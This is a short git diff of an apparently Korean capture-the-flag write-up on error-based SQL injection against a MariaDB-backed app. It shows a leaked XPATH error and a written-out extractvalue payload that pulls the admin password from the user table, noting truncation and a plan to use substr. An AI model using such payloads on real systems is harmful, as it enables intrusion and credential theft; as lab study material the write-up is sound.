@@ -27,10 +27,13 @@ uid 파라미터를 따옴표로 감싸 쿼리에 그대로 끼워넣고, 에러
 (1105, "XPATH syntax error: '~10.3.39-MariaDB-0+deb10u1'")
 ```
 error based가 가능하다
+
 2. 테이블 명과 uid=admin 으로 upw를 뽑아보자
 ```sql
 ' AND extractvalue(1, concat(CHAR(126), (SELECT upw FROM user WHERE uid='admin'))) #
 ```
+<img width="987" height="62" alt="image" src="https://github.com/user-attachments/assets/b71e00bd-af1a-4bac-adfd-911f4423c9bc" />
+
 플래그가 잘려서 나온다.
 extractvalue 에러는 약 32자까지만 보여주기 때문이였다.
 substr로 잘라서 여러번 값을 추출하자
